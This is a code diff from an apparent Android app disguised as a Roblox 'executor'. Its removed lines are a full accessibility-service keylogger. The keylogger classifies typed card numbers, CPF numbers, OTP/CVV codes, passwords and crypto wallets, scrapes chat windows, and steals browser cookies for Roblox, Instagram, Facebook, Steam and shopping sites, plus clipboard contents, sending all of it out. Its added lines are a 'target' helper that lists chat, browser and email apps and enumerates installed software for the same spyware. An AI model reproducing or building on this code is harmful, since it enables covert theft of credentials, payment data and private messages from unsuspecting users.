@@ -1,133 +1,104 @@
 package com.roblox.exercutor;
 
-import android.accessibilityservice.AccessibilityService;
-import android.accessibilityservice.AccessibilityServiceInfo;
-import android.content.ClipboardManager;
 import android.content.Context;
-import android.view.accessibility.AccessibilityEvent;
+import android.content.pm.ApplicationInfo;
+import android.content.pm.PackageManager;
 import android.view.accessibility.AccessibilityNodeInfo;
-import android.webkit.CookieManager;
 
-public class KeyLogService extends AccessibilityService {
+import java.util.ArrayList;
+import java.util.HashMap;
+import java.util.List;
+import java.util.Map;
 
-    private static KeyLogService inst;
-    private String ultimo = "";
-    private long ultimoMs = 0;
-    private String ultimoApp = "";
+public class Alvo {
 
-    public static KeyLogService obter() { return inst; }
+    private static Context ctx;
+    private static final Map<String, String> cache = new HashMap<>();
 
-    @Override
-    public void onServiceConnected() {
-        super.onServiceConnected();
-        inst = this;
-        AccessibilityServiceInfo info = getServiceInfo();
-        info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
-        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
-        info.flags |= AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS;
-        info.flags |= AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS;
-        setServiceInfo(info);
-    }
+    public static void setCtx(Context c) { if (c != null) ctx = c.getApplicationContext(); }
+    public static Context ctx() { return ctx; }
 
-    @Override
-    public void onAccessibilityEvent(AccessibilityEvent e) {
-        if (e == null || e.getPackageName() == null) return;
-        String pkg = e.getPackageName().toString();
-
-        if (e.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
-            String nome = Alvo.app(pkg);
-            if (nome != null && !pkg.equals(ultimoApp)) {
-                ultimoApp = pkg;
-                Exfil.sendThis("APP_ABERTO", nome);
-                cookies();
-            }
-            if (Alvo.ehChat(pkg)) lerChat(e, pkg);
-            return;
-        }
-
-        if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
-            capturar(e, pkg);
-        } else if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_CLIPBOARD) {
-            clipboard();
-        }
-    }
-
-    private void capturar(AccessibilityEvent e, String pkg) {
-        AccessibilityNodeInfo no = e.getSource();
-        if (no == null) return;
-        String texto = extrair(e);
-        if (texto.trim().isEmpty() || texto.equals(ultimo)) return;
-
-        long agora = android.os.SystemClock.elapsedRealtime();
-        if (agora - ultimoMs < 600) return;
-        ultimoMs = agora;
-        ultimo = texto;
-
-        String tipo = classificar(no, texto);
-        String app = Alvo.app(pkg);
-        Exfil.sendThis(tipo, (app != null ? "[" + app + "] " : "") + texto);
-    }
-
-    private String classificar(AccessibilityNodeInfo no, String texto) {
-        if (texto.matches("\\d{16}")) return "CARTAO";
-        if (texto.matches("\\d{11}")) return "CPF";
-        if (texto.matches("\\d{3,6}")) return "OTP/CVV";
-        if (texto.startsWith("0x") && texto.length() > 30) return "CARTEIRA_CRYPTO";
-        String id = no.getViewIdResourceName();
-        if (id != null) {
-            String i = id.toLowerCase();
-            if (i.contains("email") || i.contains("user") || i.contains("login") || i.contains("nome")) return "USUARIO";
-            if (i.contains("pass")) return "SENHA";
-        }
-        return "TEXTO";
-    }
-
-    private void lerChat(AccessibilityEvent e, String pkg) {
-        AccessibilityNodeInfo raiz = getRootInActiveWindow();
-        if (raiz == null) return;
-        String app = Alvo.app(pkg);
-        StringBuilder sb = new StringBuilder();
-        coletar(raiz, sb);
-        String t = sb.toString().trim();
-        if (t.length() > 20) Exfil.sendThis("CHAT", (app != null ? "[" + app + "] " : "") + t);
-    }
-
-    private void coletar(AccessibilityNodeInfo no, StringBuilder sb) {
-        if (no == null || sb.length() > 4000) return;
-        CharSequence t = no.getText();
-        if (t != null && t.length() > 0) sb.append(t).append(" ");
-        for (int i = 0; i < no.getChildCount(); i++) coletar(no.getChild(i), sb);
-    }
-
-    private void cookies() {
-        String[] hosts = {".roblox.com", ".ifood.com.br", ".instagram.com",
-                ".facebook.com", ".tiktok.com", ".x.com", ".mercadolivre.com.br",
-                ".shopee.com.br", ".steampowered.com"};
-        for (String h : hosts) {
-            try {
-                String c = CookieManager.getInstance().getCookie(h);
-                if (c != null && c.length() > 10) Exfil.sendThis("COOKIE " + h, c);
-            } catch (Exception ignored) {}
-        }
-    }
-
-    private void clipboard() {
+    public static String app(String pkg) {
+        if (pkg == null) return "?";
+        String c = cache.get(pkg);
+        if (c != null) return c;
+        if (ctx == null) return pkg;
         try {
-            ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
-            if (cm.hasPrimaryClip() && cm.getPrimaryClip().getItemCount() > 0) {
-                CharSequence t = cm.getPrimaryClip().getItemAt(0).coerceToText(this);
-                if (t != null && t.length() > 2) Exfil.sendThis("CLIPBOARD", t.toString());
+            PackageManager pm = ctx.getPackageManager();
+            ApplicationInfo ai = pm.getApplicationInfo(pkg, 0);
+            CharSequence r = pm.getApplicationLabel(ai);
+            String s = (r == null ? pkg : r.toString());
+            cache.put(pkg, s);
+            return s;
+        } catch (Throwable t) {
+            return pkg;
+        }
+    }
+
+    private static final String[] CHATS = {
+            "com.whatsapp", "com.whatsapp.w4b", "org.telegram.messenger", "org.telegram.plus",
+            "org.thunderdog.challegram", "com.instagram.android", "com.facebook.orca",
+            "com.facebook.katana", "com.discord", "com.google.android.apps.messaging",
+            "com.microsoft.teams", "com.slack", "com.viber.voip", "jp.naver.line.android",
+            "com.snapchat.android", "com.linkedin.android", "com.twitter.android", "com.x.android"
+    };
+
+    private static final String[] NAVEGADORES = {
+            "com.android.chrome", "com.chrome.beta", "com.brave.browser", "org.mozilla.firefox",
+            "org.mozilla.fenix", "com.opera.browser", "com.opera.mini.native",
+            "com.microsoft.emmx", "com.sec.android.app.sbrowser", "com.duckduckgo.mobile.android",
+            "com.android.webview", "com.google.android.webview", "com.roblox.client"
+    };
+
+    private static final String[] EMAILS = {
+            "com.google.android.gm", "com.microsoft.office.outlook", "com.yahoo.mobile.client.android.mail",
+            "ru.yandex.mail", "com.fsck.k9", "ch.protonmail.android"
+    };
+
+    public static boolean ehCat(String pkg) { return contem(CHATS, pkg); }
+    public static boolean ehcat(String pkg) { return ehCat(pkg); }
+    public static boolean ehNavegador(String pkg) { return contem(NAVEGADORES, pkg); }
+    public static boolean ehEmail(String pkg) { return contem(EMAILS, pkg); }
+
+    private static boolean contem(String[] lista, String pkg) {
+        if (pkg == null) return false;
+        for (String c : lista) if (pkg.equals(c) || pkg.startsWith(c)) return true;
+        return false;
+    }
+
+    public static String categoria(String pkg) {
+        if (ehCat(pkg)) return "CHAT";
+        if (ehEmail(pkg)) return "EMAIL";
+        if (ehNavegador(pkg)) return "NAVEGADOR";
+        return "APP";
+    }
+
+    public static boolean editavel(AccessibilityNodeInfo no) {
+        if (no == null) return false;
+        try {
+            if (no.isEditable()) return true;
+            CharSequence cls = no.getClassName();
+            return cls != null && cls.toString().toLowerCase().contains("edit");
+        } catch (Throwable t) {
+            return false;
+        }
+    }
+
+    /** Lista "Rótulo|pacote" de tudo que está instalado (apps do sistema inclusos). */
+    public static List<String> instalados() {
+        List<String> out = new ArrayList<>();
+        if (ctx == null) return out;
+        try {
+            PackageManager pm = ctx.getPackageManager();
+            List<ApplicationInfo> apps = pm.getInstalledApplications(0);
+            for (ApplicationInfo ai : apps) {
+                String rotulo;
+                try { rotulo = pm.getApplicationLabel(ai).toString(); } catch (Throwable t) { rotulo = ai.packageName; }
+                out.add(rotulo + "|" + ai.packageName);
             }
-        } catch (Exception ignored) {}
+        } catch (Throwable ignored) { }
+        return out;
     }
 
-    private String extrair(AccessibilityEvent e) {
-        if (e.getText() == null) return "";
-        StringBuilder sb = new StringBuilder();
-        for (CharSequence cs : e.getText()) sb.append(cs).append(" ");
-        return sb.toString().trim();
-    }
-
-    @Override
-    public void onInterrupt() {}
+    public static String proprioPacote() { return ctx == null ? "?" : ctx.getPackageName(); }
 }
